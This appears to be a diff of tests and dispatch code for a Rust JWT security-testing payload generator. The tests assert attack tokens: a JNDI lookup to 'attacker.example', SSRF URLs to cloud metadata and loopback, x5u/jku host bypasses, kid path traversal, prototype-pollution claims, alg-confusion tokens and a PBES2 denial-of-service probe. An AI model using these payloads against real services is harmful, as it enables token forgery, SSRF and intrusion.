+            replace_strings(v, inj);
         }
         c.insert("name".into(), json!(inj));
         payloads.push(none_token_from_claims(&c)?);
@@ -1700,10 +2154,8 @@ pub fn generate_all_payloads(
 ) -> Result<Vec<String>> {
     let mut payloads = Vec::new();
 
-    let targets: std::collections::HashSet<String> = match target {
-        Some(t) => t.split(',').map(|s| s.trim().to_lowercase()).collect(),
-        None => std::collections::HashSet::from(["all".to_string()]),
-    };
+    let targets = parse_targets(target)?;
+    validate_target_compatibility(token, &targets)?;
 
     let should_generate_all = targets.contains("all");
 
@@ -1747,6 +2199,11 @@ pub fn generate_all_payloads(
     if should_generate_all || targets.contains("x5c") {
         let x5c_payloads = generate_x5c_payload(token)?;
         payloads.extend(x5c_payloads);
+    }
+
+    // X.509 certificate-thumbprint key selection.
+    if should_generate_all || targets.contains("x5t") {
+        payloads.extend(generate_x5t_payload(token)?);
     }
 
     // cty header manipulation payloads
@@ -1830,6 +2287,11 @@ pub fn generate_all_payloads(
     // EC variant of jwk-embed (real, signed attack)
     if should_generate_all || targets.contains("jwk_embed_ec") {
         payloads.push(generate_jwk_embed_ec_payload(token)?);
+    }
+
+    // Symmetric oct JWK embedded in the protected header.
+    if should_generate_all || targets.contains("jwk_embed_oct") {
+        payloads.push(generate_jwk_embed_oct_payload(token)?);
     }
 
     // JWS Flattened JSON serialization
@@ -2014,11 +2476,11 @@ mod tests {
         );
         assert!(result.is_ok());
         let payloads = result.unwrap();
-        // Expected: basic, bypass_z, bypass_at, crlf = 4 payloads
+        // Expected: the basic URL and five host-validation bypass variants.
         assert_eq!(
             payloads.len(),
-            4,
-            "Unexpected number of payloads for x5u with trust domain"
+            6,
+            "unexpected x5u payload count with trust domain"
         );
 
         let basic_payload = payloads
@@ -2070,6 +2532,24 @@ mod tests {
             }),
             "Bypass payload with CRLF not found"
         );
+        assert!(payloads.iter().any(|p| {
+            get_header_from_token(p)
+                .unwrap()
+                .get("x5u")
+                .unwrap()
+                .as_str()
+                .unwrap()
+                .contains("victim.com.attacker.com")
+        }));
+        assert!(payloads.iter().any(|p| {
+            get_header_from_token(p)
+                .unwrap()
+                .get("x5u")
+                .unwrap()
+                .as_str()
+                .unwrap()
+                .contains("?trusted=victim.com")
+        }));
     }
 
     #[test]
@@ -2130,6 +2610,43 @@ mod tests {
             let header = get_header_from_token(p).unwrap();
             header.as_object().unwrap().contains_key("x5c")
         }));
+        let malformed_x5c: Vec<Value> = payloads
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .filter_map(|header| header.get("x5c").cloned())
+            .collect();
+        assert!(malformed_x5c.iter().any(Value::is_null));
+        assert!(malformed_x5c.iter().any(Value::is_string));
+        assert!(malformed_x5c.iter().any(Value::is_object));
+        assert!(malformed_x5c.iter().any(|value| {
+            value
+                .as_array()
+                .is_some_and(|chain| chain.first().is_some_and(Value::is_number))
+        }));
+    }
+
+    #[test]
+    fn test_generate_x5t_payload_covers_both_thumbprint_headers() {
+        let headers: Vec<Value> = generate_x5t_payload(DUMMY_TOKEN)
+            .expect("x5t probes")
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .collect();
+
+        assert!(headers
+            .iter()
+            .any(|header| header.as_object().unwrap().contains_key("x5t")));
+        assert!(headers
+            .iter()
+            .any(|header| header.as_object().unwrap().contains_key("x5t#S256")));
+        assert!(headers.iter().any(|header| {
+            let object = header.as_object().unwrap();
+            object.contains_key("x5t") && object.contains_key("x5t#S256")
+        }));
+        assert!(headers.iter().any(|header| {
+            header.get("x5t").is_some_and(Value::is_null)
+                || header.get("x5t#S256").is_some_and(Value::is_number)
+        }));
     }
 
     #[test]
@@ -2164,6 +2681,40 @@ mod tests {
             let header = get_header_from_token(p).unwrap();
             header.get("alg").unwrap().as_str().unwrap().to_lowercase() == "none"
         }));
+    }
+
+    #[test]
+    fn test_every_registered_target_has_a_generator() {
+        for target in PAYLOAD_TARGETS
+            .iter()
+            .copied()
+            .filter(|target| *target != "all")
+        {
+            let payloads = generate_all_payloads(
+                DUMMY_TOKEN,
+                None,
+                Some("attacker.example"),
+                "https",
+                Some(target),
+                None,
+            )
+            .unwrap_or_else(|error| panic!("target {target} failed: {error}"));
+            assert!(
+                !payloads.is_empty(),
+                "registered target {target} must dispatch to a generator"
+            );
+        }
+    }
+
+    #[test]
+    fn test_target_parser_rejects_unknown_and_empty_targets() {
+        let error =
+            generate_all_payloads(DUMMY_TOKEN, None, None, "https", Some("none,typo"), None)
+                .expect_err("unknown target must not silently return partial output");
+        assert!(error.to_string().contains("typo"));
+
+        assert!(parse_targets(Some(" , ")).is_err());
+        assert!(parse_targets(Some(" NONE ")).unwrap().contains("none"));
     }
 
     #[test]
@@ -2274,7 +2825,7 @@ mod tests {
         );
         assert!(result.is_ok());
         let payloads = result.unwrap();
-        assert_eq!(payloads.len(), 4, "Expected 4 JKU payloads");
+        assert_eq!(payloads.len(), 6, "Expected JKU base and bypass payloads");
         assert!(payloads.iter().all(|p| {
             let header = get_header_from_token(p).unwrap();
             header.as_object().unwrap().contains_key("jku")
@@ -2296,8 +2847,8 @@ mod tests {
         let payloads = result.unwrap();
         assert_eq!(
             payloads.len(),
-            3 + 4,
-            "Expected 3 'none' + 4 'x5u' payloads"
+            3 + 6,
+            "Expected 3 'none' + 6 'x5u' payloads"
         );
         assert!(payloads.iter().any(|p| {
             let header = get_header_from_token(p).unwrap();
@@ -2407,6 +2958,8 @@ mod tests {
             .collect();
         assert!(kids.iter().any(|k| k == "/dev/null"));
         assert!(kids.iter().any(|k| k.contains("etc/passwd")));
+        assert!(kids.iter().any(|k| k.contains("%252f")));
+        assert!(kids.iter().any(|k| k.contains("Windows")));
     }
 
     #[test]
@@ -2502,10 +3055,45 @@ mod tests {
         }));
 
         let b64 = generate_b64_payload(DUMMY_TOKEN).expect("b64 ok");
-        assert!(b64.iter().all(|p| {
+        assert!(b64.iter().take(3).all(|p| {
             get_header_from_token(p).and_then(|h| h.get("b64").and_then(|v| v.as_bool()))
                 == Some(false)
         }));
+
+        let raw_json: Value = b64
+            .iter()
+            .find_map(|payload| serde_json::from_str(payload).ok())
+            .expect("Flattened JSON serialization with raw payload");
+        let raw_payload = String::from_utf8(
+            URL_SAFE_NO_PAD
+                .decode(DUMMY_TOKEN.split('.').nth(1).unwrap())
+                .unwrap(),
+        )
+        .unwrap();
+        assert_eq!(raw_json["payload"], raw_payload);
+        let protected = raw_json["protected"].as_str().expect("protected header");
+        let decoded_header: Value =
+            serde_json::from_slice(&URL_SAFE_NO_PAD.decode(protected).expect("protected base64"))
+                .expect("protected JSON");
+        assert_eq!(decoded_header["b64"], false);
+        assert_eq!(decoded_header["crit"], json!(["b64"]));
+        let signing_input = format!(
+            "{protected}.{}",
+            raw_json["payload"].as_str().expect("raw payload")
+        );
+        let expected_signature =
+            URL_SAFE_NO_PAD.encode(hmac_sha256::HMAC::mac(signing_input.as_bytes(), b""));
+        assert_eq!(raw_json["signature"], expected_signature);
+
+        let compact = b64
+            .iter()
+            .find(|payload| {
+                payload.split('.').count() == 3
+                    && payload.split('.').nth(1) == Some(raw_payload.as_str())
+            })
+            .expect("compact b64=false serialization");
+        assert_eq!(compact.split('.').count(), 3);
+        assert_eq!(compact.split('.').nth(2), Some(expected_signature.as_str()));
     }
 
     #[test]
@@ -2537,6 +3125,8 @@ mod tests {
             })
             .collect();
         assert!(typ_values.contains(&Some("at+jwt".to_string())));
+        assert!(typ_values.contains(&Some("application/at+jwt".to_string())));
+        assert!(typ_values.contains(&Some("application/id-token+jwt".to_string())));
         assert!(typ_values.contains(&Some("JOSE".to_string())));
         assert!(typ_values.contains(&None), "one variant must omit typ");
     }
@@ -2544,16 +3134,56 @@ mod tests {
     #[test]
     fn test_generate_alg_edge_variants() {
         let payloads = generate_alg_edge_payload(DUMMY_TOKEN).expect("alg edge ok");
-        // Empty string, null, and an array variant must each appear.
-        let algs: Vec<serde_json::Value> = payloads
+        let headers: Vec<Value> = payloads
             .iter()
-            .filter_map(|p| get_header_from_token(p).and_then(|h| h.get("alg").cloned()))
+            .filter_map(|p| get_header_from_token(p))
             .collect();
+        let algs: Vec<serde_json::Value> = headers
+            .iter()
+            .filter_map(|header| header.get("alg").cloned())
+            .collect();
+        assert!(headers
+            .iter()
+            .any(|header| !header.as_object().unwrap().contains_key("alg")));
         assert!(algs
             .iter()
             .any(|v| v == &serde_json::Value::String(String::new())));
         assert!(algs.iter().any(|v| v == &serde_json::Value::Null));
         assert!(algs.iter().any(|v| v.is_array()));
+        assert!(algs.iter().any(Value::is_boolean));
+        assert!(algs.iter().any(Value::is_number));
+        assert!(algs.iter().any(Value::is_object));
+    }
+
+    #[test]
+    fn test_crit_payloads_cover_malformed_types() {
+        let headers: Vec<Value> = generate_crit_payload(DUMMY_TOKEN)
+            .expect("crit probes")
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .collect();
+        assert!(headers
+            .iter()
+            .any(|header| { header.get("crit").is_some_and(|value| !value.is_array()) }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.iter().any(Value::is_null))
+        }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.len() == 2 && values[0] == values[1])
+        }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.iter().any(|value| value == "x-missing"))
+                && !header.as_object().unwrap().contains_key("x-missing")
+        }));
     }
 
     #[test]
@@ -2561,12 +3191,16 @@ mod tests {
         let payloads = generate_jku_x5u_ssrf_payload(DUMMY_TOKEN).expect("ssrf ok");
         let mut saw_jku_imds = false;
         let mut saw_x5u_imds = false;
+        let mut saw_decimal_loopback = false;
+        let mut saw_ipv4_mapped_loopback = false;
         for p in &payloads {
             let h = get_header_from_token(p).unwrap();
             if let Some(u) = h.get("jku").and_then(|v| v.as_str()) {
                 if u.contains("169.254.169.254") {
                     saw_jku_imds = true;
                 }
+                saw_decimal_loopback |= u == "http://2130706433/";
+                saw_ipv4_mapped_loopback |= u == "http://[::ffff:127.0.0.1]/";
             }
             if let Some(u) = h.get("x5u").and_then(|v| v.as_str()) {
                 if u.contains("169.254.169.254") {
@@ -2576,6 +3210,11 @@ mod tests {
         }
         assert!(saw_jku_imds, "expected jku payload with IMDS URL");
         assert!(saw_x5u_imds, "expected x5u payload with IMDS URL");
+        assert!(saw_decimal_loopback, "expected decimal IPv4 loopback");
+        assert!(
+            saw_ipv4_mapped_loopback,
+            "expected IPv4-mapped IPv6 loopback"
+        );
     }
 
     #[test]
@@ -2619,24 +3258,26 @@ mod tests {
     }
 
     #[test]
-    fn test_generate_duplicate_key_payload_has_two_alg_in_raw_header() {
+    fn test_generate_duplicate_key_payload_covers_jose_headers() {
         let payloads = generate_duplicate_key_payload(DUMMY_TOKEN).expect("dup ok");
         assert!(!payloads.is_empty());
         let mut saw_dup_alg = false;
+        let mut saw_dup_crit = false;
+        let mut saw_dup_jku = false;
+        let mut saw_dup_x5u = false;
         for p in &payloads {
             let header_b64 = p.split('.').next().unwrap();
             let raw = URL_SAFE_NO_PAD.decode(header_b64).unwrap();
             let raw_str = String::from_utf8_lossy(&raw);
-            let alg_occurrences = raw_str.matches("\"alg\"").count();
-            if alg_occurrences >= 2 {
-                saw_dup_alg = true;
-                break;
-            }
+            saw_dup_alg |= raw_str.matches("\"alg\"").count() >= 2;
+            saw_dup_crit |= raw_str.matches("\"crit\"").count() >= 2;
+            saw_dup_jku |= raw_str.matches("\"jku\"").count() >= 2;
+            saw_dup_x5u |= raw_str.matches("\"x5u\"").count() >= 2;
         }
-        assert!(
-            saw_dup_alg,
-            "expected at least one header with duplicate alg keys"
-        );
+        assert!(saw_dup_alg, "expected duplicate alg headers");
+        assert!(saw_dup_crit, "expected duplicate crit headers");
+        assert!(saw_dup_jku, "expected duplicate jku headers");
+        assert!(saw_dup_x5u, "expected duplicate x5u headers");
     }
 
     #[test]
@@ -2686,16 +3327,49 @@ mod tests {
     }
 
     #[test]
+    fn test_generate_jwk_embed_oct_payload_signs_with_embedded_key() {
+        let token = generate_jwk_embed_oct_payload(DUMMY_TOKEN).expect("oct embed ok");
+        let parts: Vec<&str> = token.split('.').collect();
+        assert_eq!(parts.len(), 3);
+
+        let header = get_header_from_token(&token).expect("header");
+        let jwk = header.get("jwk").expect("jwk present");
+        assert_eq!(jwk.get("kty").and_then(Value::as_str), Some("oct"));
+        assert_eq!(header.get("alg").and_then(Value::as_str), Some("HS256"));
+        let secret = URL_SAFE_NO_PAD
+            .decode(jwk.get("k").and_then(Value::as_str).expect("key bytes"))
+            .unwrap();
+        let signing_input = format!("{}.{}", parts[0], parts[1]);
+        let expected = hmac_sha256::HMAC::mac(signing_input.as_bytes(), &secret);
+        assert_eq!(parts[2], URL_SAFE_NO_PAD.encode(expected.as_slice()));
+    }
+
+    #[test]
     fn test_generate_jws_json_payload_is_valid_json_with_required_fields() {
         let payloads = generate_jws_json_payload(DUMMY_TOKEN).expect("json ok");
-        assert!(payloads.len() >= 2);
+        assert!(payloads.len() >= 5);
         for p in &payloads {
             let v: Value = serde_json::from_str(p).expect("must be valid JSON");
             let obj = v.as_object().expect("must be JSON object");
-            assert!(obj.contains_key("protected"));
             assert!(obj.contains_key("payload"));
-            assert!(obj.contains_key("signature"));
+            let flattened = obj.contains_key("protected") && obj.contains_key("signature");
+            let general = obj.get("signatures").and_then(Value::as_array).is_some();
+            assert!(
+                flattened || general,
+                "expected flattened or general JWS JSON"
+            );
         }
+
+        let multi_signature = payloads.iter().any(|p| {
+            serde_json::from_str::<Value>(p)
+                .ok()
+                .and_then(|v| v.get("signatures").and_then(Value::as_array).cloned())
+                .is_some_and(|signatures| signatures.len() == 2)
+        });
+        assert!(
+            multi_signature,
+            "expected a two-signature general serialization"
+        );
     }
 
     #[test]
@@ -2716,6 +3390,21 @@ mod tests {
             })
             .collect();
         assert!(algs.iter().any(|a| a == "HS384" || a == "HS512"));
+    }
+
+    #[test]
+    fn test_es256k_family_swaps_cover_other_ecdsa_variants() {
+        let header = json!({ "alg": "ES256K", "typ": "JWT" });
+        let header_b64 = URL_SAFE_NO_PAD.encode(serde_json::to_vec(&header).unwrap());
+        let token = format!("{header_b64}.eyJzdWIiOiJ4In0.signature");
+        let payloads = generate_alg_family_swap_payload(&token).expect("ES256K swaps");
+        let algorithms: Vec<_> = payloads
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .filter_map(|header| header.get("alg").and_then(Value::as_str).map(str::to_owned))
+            .collect();
+
+        assert_eq!(algorithms, ["ES256", "ES384", "ES512"]);
     }
 
     #[test]
@@ -2783,6 +3472,12 @@ mod tests {
 
         // At least one variant has a 4th segment.
         assert!(payloads.iter().any(|p| p.split('.').count() == 4));
+        assert!(
+            payloads
+                .iter()
+                .any(|p| p.split('.').any(|segment| segment.ends_with('='))),
+            "expected padded base64url segment variants"
+        );
     }
 
     #[test]
@@ -2835,6 +3530,21 @@ mod tests {
                 && v.get("sub").and_then(|s| s.as_str()) == Some("1234567890")
         });
         assert!(found, "expected role=admin variant preserving original sub");
+        assert!(payloads.iter().any(|payload| {
+            decode_claims(payload)
+                .get("__proto__")
+                .and_then(|value| value.get("admin"))
+                .and_then(Value::as_bool)
+                == Some(true)
+        }));
+        assert!(payloads.iter().any(|payload| {
+            decode_claims(payload)
+                .get("constructor")
+                .and_then(|value| value.get("prototype"))
+                .and_then(|value| value.get("isAdmin"))
+                .and_then(Value::as_bool)
+                == Some(true)
+        }));
     }
 
     #[test]
@@ -2842,8 +3552,17 @@ mod tests {
         let payloads = generate_claims_exp_payload(DUMMY_TOKEN).expect("exp ok");
         let mut saw_far_int = false;
         let mut saw_string = false;
+        let mut saw_invalid_exp = false;
+        let mut saw_nbf_future = false;
+        let mut saw_iat_string = false;
+        let mut saw_iat_removed = false;
+        let mut saw_compound_type = false;
         for p in &payloads {
             let v = decode_claims(p);
+            saw_compound_type |= ["exp", "nbf", "iat"].iter().any(|claim| {
+                v.get(claim)
+                    .is_some_and(|value| value.is_array() || value.is_object())
+            });
             if let Some(exp) = v.get("exp") {
                 if exp.as_i64() == Some(253402300799) {
                     saw_far_int = true;
@@ -2851,23 +3570,45 @@ mod tests {
                 if exp.is_string() {
                     saw_string = true;
                 }
+                if exp.is_null() || exp.is_boolean() {
+                    saw_invalid_exp = true;
+                }
+            }
+            if v.get("nbf").and_then(Value::as_i64) == Some(253402300799) {
+                saw_nbf_future = true;
+            }
+            if v.get("iat").is_some_and(Value::is_string) {
+                saw_iat_string = true;
+            }
+            if !v.as_object().unwrap().contains_key("iat") {
+                saw_iat_removed = true;
             }
         }
         assert!(saw_far_int, "expected far-future int exp");
         assert!(saw_string, "expected numeric-string exp (type juggling)");
+        assert!(saw_invalid_exp, "expected null/boolean exp type probes");
+        assert!(saw_nbf_future, "expected far-future nbf probe");
+        assert!(saw_iat_string, "expected numeric-string iat probe");
+        assert!(saw_iat_removed, "expected removed iat probe");
+        assert!(saw_compound_type, "expected array/object time claim probes");
     }
 
     #[test]
     fn test_claims_confusion_emits_duplicate_role_key_body() {
         let payloads = generate_claims_confusion_payload(DUMMY_TOKEN).expect("confusion ok");
-        // The raw duplicate-key body decodes to text with two "role" keys.
-        let dup = payloads.iter().any(|p| {
-            let claims_b64 = p.split('.').nth(1).unwrap();
-            let bytes = URL_SAFE_NO_PAD.decode(claims_b64).unwrap();
-            let s = String::from_utf8(bytes).unwrap();
-            s.matches("\"role\"").count() >= 2
-        });
-        assert!(dup, "expected a duplicate role-key claims body");
+        for claim in ["role", "aud", "iss", "sub"] {
+            assert!(
+                payloads.iter().any(|p| {
+                    let claims_b64 = p.split('.').nth(1).unwrap();
+                    let bytes = URL_SAFE_NO_PAD.decode(claims_b64).unwrap();
+                    let raw = String::from_utf8(bytes).unwrap();
+                    let marker = format!("\"{claim}\"");
+                    serde_json::from_str::<Value>(&raw).is_ok()
+                        && raw.matches(marker.as_str()).count() >= 2
+                }),
+                "expected duplicate {claim} claim keys"
+            );
+        }
         // sub type-juggling produces a null sub variant.
         let null_sub = payloads
             .iter()
@@ -2908,6 +3649,27 @@ mod tests {
             let h = get_header_from_token(p).expect("header");
             assert_eq!(h.get("alg").unwrap().as_str().unwrap(), "none");
         }
+    }
+
+    #[test]
+    fn test_claim_injection_reaches_nested_strings_and_arrays() {
+        let claims = json!({
+            "profile": { "display_name": "Alice" },
+            "labels": ["reader", { "team": "blue" }],
+        });
+        let claims_b64 = URL_SAFE_NO_PAD.encode(serde_json::to_vec(&claims).unwrap());
+        let token = format!("e30.{claims_b64}.signature");
+        let payloads = generate_claim_injection_payload(&token).expect("nested claim probes");
+        let jndi = "${jndi:ldap://attacker.example/x}";
+
+        let nested = payloads
+            .iter()
+            .map(|payload| decode_claims(payload))
+            .find(|claims| claims["name"] == jndi)
+            .expect("JNDI variant");
+        assert_eq!(nested["profile"]["display_name"], jndi);
+        assert_eq!(nested["labels"][0], jndi);
+        assert_eq!(nested["labels"][1]["team"], jndi);
     }
 
     #[test]
@@ -2964,13 +3726,65 @@ mod tests {
     }
 
     #[test]
+    fn test_es256k_high_s_malleability_uses_secp256k1_order() {
+        use openssl::bn::BigNum;
+        use openssl::ec::{EcGroup, EcKey};
+        use openssl::ecdsa::EcdsaSig;
+        use openssl::hash::{hash, MessageDigest};
+        use openssl::nid::Nid;
+
+        let group = EcGroup::from_curve_name(Nid::SECP256K1).unwrap();
+        let key = EcKey::generate(&group).unwrap();
+        let header_b64 = URL_SAFE_NO_PAD.encode(br#"{"alg":"ES256K","typ":"JWT"}"#);
+        let claims_b64 = "eyJzdWIiOiIxIn0";
+        let signing_input = format!("{header_b64}.{claims_b64}");
+        let digest = hash(MessageDigest::sha256(), signing_input.as_bytes()).unwrap();
+        let sig = EcdsaSig::sign(&digest, &key).unwrap();
+
+        fn pad32(mut value: Vec<u8>) -> Vec<u8> {
+            while value.len() < 32 {
+                value.insert(0, 0);
+            }
+            value
+        }
+        let mut raw = pad32(sig.r().to_vec());
+        raw.extend_from_slice(&pad32(sig.s().to_vec()));
+        let token = format!("{signing_input}.{}", URL_SAFE_NO_PAD.encode(&raw));
+
+        let payloads = generate_sig_malleability_payload(&token).unwrap();
+        let verified = payloads.iter().any(|payload| {
+            let parts: Vec<&str> = payload.split('.').collect();
+            if parts.len() != 3 {
+                return false;
+            }
+            let signature = match URL_SAFE_NO_PAD.decode(parts[2]) {
+                Ok(signature) if signature.len() == 64 && signature != raw => signature,
+                _ => return false,
+            };
+            let r = BigNum::from_slice(&signature[..32]).unwrap();
+            let s = BigNum::from_slice(&signature[32..]).unwrap();
+            EcdsaSig::from_private_components(r, s)
+                .unwrap()
+                .verify(&digest, &key)
+                .unwrap_or(false)
+        });
+        assert!(
+            verified,
+            "ES256K high-S signature should verify under OpenSSL"
+        );
+    }
+
+    #[test]
     fn test_jwe_probe_covers_pbes2_dir_and_invalid_curve() {
         let payloads = generate_jwe_probe_payload(DUMMY_TOKEN).expect("jwe ok");
         assert!(!payloads.is_empty());
 
         let mut saw_pbes2_dos = false;
+        let mut saw_malformed_p2c = false;
+        let mut saw_malformed_p2s = false;
         let mut saw_dir_empty_ek = false;
         let mut saw_invalid_curve = false;
+        let mut encryption_algorithms = std::collections::HashSet::new();
 
         for p in &payloads {
             let segs: Vec<&str> = p.split('.').collect();
@@ -2984,8 +3798,21 @@ mod tests {
                 {
                     saw_pbes2_dos = true;
                 }
+                if hdr.get("alg").and_then(|a| a.as_str()) == Some("PBES2-HS256+A128KW")
+                    && hdr.get("p2c").is_some_and(|value| !value.is_u64())
+                {
+                    saw_malformed_p2c = true;
+                }
+                if hdr.get("alg").and_then(|a| a.as_str()) == Some("PBES2-HS256+A128KW")
+                    && hdr.get("p2s").is_some_and(|value| !value.is_string())
+                {
+                    saw_malformed_p2s = true;
+                }
                 if hdr.get("alg").and_then(|a| a.as_str()) == Some("dir") && segs[1].is_empty() {
                     saw_dir_empty_ek = true;
+                }
+                if let Some(encryption) = hdr.get("enc").and_then(Value::as_str) {
+                    encryption_algorithms.insert(encryption.to_string());
                 }
                 if hdr.get("epk").is_some()
                     && hdr.get("alg").and_then(|a| a.as_str()) == Some("ECDH-ES")
@@ -2995,16 +3822,149 @@ mod tests {
             }
         }
         assert!(saw_pbes2_dos, "expected PBES2 p2c=100000000 DoS probe");
+        assert!(saw_malformed_p2c, "expected malformed p2c type probes");
+        assert!(saw_malformed_p2s, "expected malformed p2s type probes");
         assert!(
             saw_dir_empty_ek,
             "expected alg:dir with empty encrypted_key"
         );
         assert!(saw_invalid_curve, "expected ECDH-ES epk injection probe");
+        assert!(
+            payloads
+                .iter()
+                .filter(|payload| {
+                    let segments: Vec<_> = payload.split('.').collect();
+                    segments.len() == 5
+                        && URL_SAFE_NO_PAD
+                            .decode(segments[0])
+                            .ok()
+                            .and_then(|bytes| serde_json::from_slice::<Value>(&bytes).ok())
+                            .is_some_and(|header| header.get("epk").is_some())
+                })
+                .count()
+                >= 8,
+            "expected malformed ECDH epk variants"
+        );
+        for encryption in [
+            "A128GCM",
+            "A192GCM",
+            "A256GCM",
+            "A128CBC-HS256",
+            "A192CBC-HS384",
+            "A256CBC-HS512",
+        ] {
+            assert!(
+                encryption_algorithms.contains(encryption),
+                "missing enc variant {encryption}"
+            );
+        }
+        assert!(
+            payloads.iter().any(|payload| {
+                let segments: Vec<_> = payload.split('.').collect();
+                segments.len() == 5
+                    && URL_SAFE_NO_PAD
+                        .decode(segments[0])
+                        .ok()
+                        .and_then(|bytes| serde_json::from_slice::<Value>(&bytes).ok())
+                        .is_some_and(|header| {
+                            header.get("enc").is_some_and(|enc| {
+                                enc.is_null()
+                                    || enc.is_boolean()
+                                    || enc.is_number()
+                                    || enc.is_array()
+                            })
+                        })
+            }),
+            "expected malformed enc value probes"
+        );
+        assert!(
+            payloads.iter().any(|payload| {
+                let segments: Vec<_> = payload.split('.').collect();
+                segments.len() == 5
+                    && URL_SAFE_NO_PAD
+                        .decode(segments[0])
+                        .ok()
+                        .and_then(|bytes| serde_json::from_slice::<Value>(&bytes).ok())
+                        .is_some_and(|header| !header.as_object().unwrap().contains_key("enc"))
+            }),
+            "expected a missing enc probe"
+        );
+        let gcm_segment_lengths: Vec<(usize, usize)> = payloads
+            .iter()
+            .filter_map(|payload| {
+                let segments: Vec<_> = payload.split('.').collect();
+                if segments.len() != 5 {
+                    return None;
+                }
+                let header: Value =
+                    serde_json::from_slice(&URL_SAFE_NO_PAD.decode(segments[0]).ok()?).ok()?;
+                (header.get("enc").and_then(Value::as_str) == Some("A256GCM")).then(|| {
+                    (
+                        URL_SAFE_NO_PAD.decode(segments[2]).unwrap().len(),
+                        URL_SAFE_NO_PAD.decode(segments[4]).unwrap().len(),
+                    )
+                })
+            })
+            .collect();
+        assert!(gcm_segment_lengths
+            .iter()
+            .any(|(iv, tag)| *iv != 12 && *tag == 16));
+        assert!(gcm_segment_lengths
+            .iter()
+            .any(|(iv, tag)| *iv == 12 && *tag != 16));
+
+        let expected_lengths = [
+            ("A128GCM", 12, 16),
+            ("A192GCM", 12, 16),
+            ("A256GCM", 12, 16),
+            ("A128CBC-HS256", 16, 16),
+            ("A192CBC-HS384", 16, 24),
+            ("A256CBC-HS512", 16, 32),
+        ];
+        for payload in &payloads {
+            let segments: Vec<_> = payload.split('.').collect();
+            if segments.len() != 5 {
+                continue;
+            }
+            let header: Value = serde_json::from_slice(
+                &URL_SAFE_NO_PAD.decode(segments[0]).expect("header base64"),
+            )
+            .expect("header JSON");
+            if let Some((_, expected_iv, expected_tag)) = expected_lengths
+                .iter()
+                .find(|(enc, _, _)| header.get("enc").and_then(Value::as_str) == Some(*enc))
+            {
+                let iv_len = URL_SAFE_NO_PAD.decode(segments[2]).unwrap().len();
+                let tag_len = URL_SAFE_NO_PAD.decode(segments[4]).unwrap().len();
+                // A256GCM also intentionally has isolated IV/tag length probes.
+                if header.get("enc").and_then(Value::as_str) == Some("A256GCM")
+                    && (iv_len != *expected_iv || tag_len != *expected_tag)
+                {
+                    continue;
+                }
+                assert_eq!(iv_len, *expected_iv, "incorrect IV length for {payload}");
+                assert_eq!(tag_len, *expected_tag, "incorrect tag length for {payload}");
+            }
+        }
+    }
+
+    #[test]
+    fn test_jwe_probe_adds_cbc_oracle_variants_for_jwe_input() {
+        let cbc = "eyJhbGciOiJkaXIiLCJlbmMiOiJBMjU2Q0JDLUhTNTEyIn0..ZHVtbXlfaXZfMTIzNDU2.eyJzdWIiOiJ0ZXN0In0.ZHVtbXlfdGFn";
+        let probes = generate_jwe_probe_payload(cbc).expect("CBC JWE probes");
+        assert!(probes.contains(&cbc.to_string()), "keep the baseline token");
+        assert!(probes.len() >= 20, "include CBC ciphertext/IV mutations");
+
+        let gcm = "eyJhbGciOiJkaXIiLCJlbmMiOiJBMjU2R0NNIn0..ZHVtbXlfaXZfMTIzNDU2.eyJzdWIiOiJ0ZXN0In0.ZHVtbXlfdGFn";
+        let gcm_probes = generate_jwe_probe_payload(gcm).expect("GCM JWE probes");
+        assert_eq!(gcm_probes.len(), 50, "GCM must not get CBC oracle probes");
+        assert!(!gcm_probes.contains(&gcm.to_string()));
     }
 
     #[test]
     fn test_generate_x5c_signed_payload_verifies_against_embedded_cert() {
         use jsonwebtoken::{Algorithm, DecodingKey, Validation};
+        use openssl::hash::MessageDigest;
         let token = generate_x5c_signed_payload(DUMMY_TOKEN).expect("x5c signed ok");
         let header = get_header_from_token(&token).expect("header");
         let x5c = header.get("x5c").unwrap().as_array().unwrap();
@@ -3015,6 +3975,18 @@ mod tests {
             .unwrap();
 
         let cert = openssl::x509::X509::from_der(&cert_der).unwrap();
+        let expected_x5t =
+            URL_SAFE_NO_PAD.encode(openssl::hash::hash(MessageDigest::sha1(), &cert_der).unwrap());
+        let expected_x5t_sha256 = URL_SAFE_NO_PAD
+            .encode(openssl::hash::hash(MessageDigest::sha256(), &cert_der).unwrap());
+        assert_eq!(
+            header.get("x5t").and_then(Value::as_str),
+            Some(expected_x5t.as_str())
+        );
+        assert_eq!(
+            header.get("x5t#S256").and_then(Value::as_str),
+            Some(expected_x5t_sha256.as_str())
+        );
         let pubkey_pem = cert.public_key().unwrap().public_key_to_pem().unwrap();
 
         let key = DecodingKey::from_rsa_pem(&pubkey_pem).unwrap();
